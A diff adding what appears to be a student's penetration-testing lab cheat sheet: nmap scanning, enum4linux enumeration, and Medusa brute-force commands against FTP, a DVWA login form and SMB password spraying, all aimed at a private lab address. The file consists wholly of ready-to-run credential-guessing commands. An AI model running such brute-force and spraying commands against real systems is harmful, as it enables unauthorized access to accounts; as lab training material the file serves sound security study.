@@ -1,0 +1,17 @@
+# Nmap
+nmap -sV -p 21,22,80,445,139 192.168.56.101
+
+# Enum4Linux
+enum4linux -a 192.168.56.101 | tee output.txt
+
+# FTP - Medusa
+medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
+
+# DVWA - Medusa
+medusa -h 192.168.56.101 -U users.txt -P pass.txt -M http \
+-m PAGE: '/dvwa/login.php' \
+-m FORM: 'username=^User^&password=^PASS^&Login=Login' \
+-m 'FAIL=Login failed' -t 6
+
+# SMB - Password Spraying
+medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
